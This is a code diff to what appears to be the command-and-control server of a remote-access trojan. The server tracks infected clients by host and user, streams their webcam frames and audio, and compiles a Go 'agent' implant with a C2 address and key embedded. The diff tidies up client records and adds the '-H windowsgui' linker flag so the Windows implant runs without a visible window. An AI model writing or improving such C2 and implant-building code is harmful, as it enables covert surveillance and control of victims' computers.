@@ -203,10 +203,20 @@ const server = http.createServer(async (req, res) => {
         camSubs: new Set(), camFrames: 0, camFps: 0, camFrame: null,
         audioChunks: [], audioSeq: 0, audioWaiters: new Set()
       };
+
+      const host = String(b.host || '?').slice(0, 64);
+      const user = String(b.user || '?').slice(0, 64);
+
+      for (const [oid, oc] of CLIENTS) {
+        if (oid === id) continue;
+        if (oc.host === host && oc.user === user && oc.subs.size === 0 && oc.camSubs.size === 0) {
+          CLIENTS.delete(oid);
+        }
+      }
+
       Object.assign(c, {
-        host: String(b.host || '?').slice(0, 64),
+        host, user,
         os: String(b.os || '?').slice(0, 64),
-        user: String(b.user || '?').slice(0, 64),
         tag: String(b.tag || '').slice(0, 32),
         build: String(b.build || '').slice(0, 32),
         ip: clientIp(req),
@@ -500,7 +510,7 @@ const server = http.createServer(async (req, res) => {
     try {
       fs.copyFileSync(path.join(ROOT, 'agent.go'), path.join(dir, 'agent.go'));
       fs.writeFileSync(path.join(dir, 'go.mod'), 'module agent\n\ngo 1.21\n');
-      const ld = `-s -w -X main.c2=${c2} -X main.key=${KEY} -X main.tag=${tag} -X main.build=${name}`;
+      const ld = `-s -w -H windowsgui -X main.c2=${c2} -X main.key=${KEY} -X main.tag=${tag} -X main.build=${name}`;
       await exec(GO_BIN, ['build', '-trimpath', '-ldflags', ld, '-o', out, '.'], {
         cwd: dir, env: goEnv(), timeout: 300000, maxBuffer: 8 * 1024 * 1024
       });
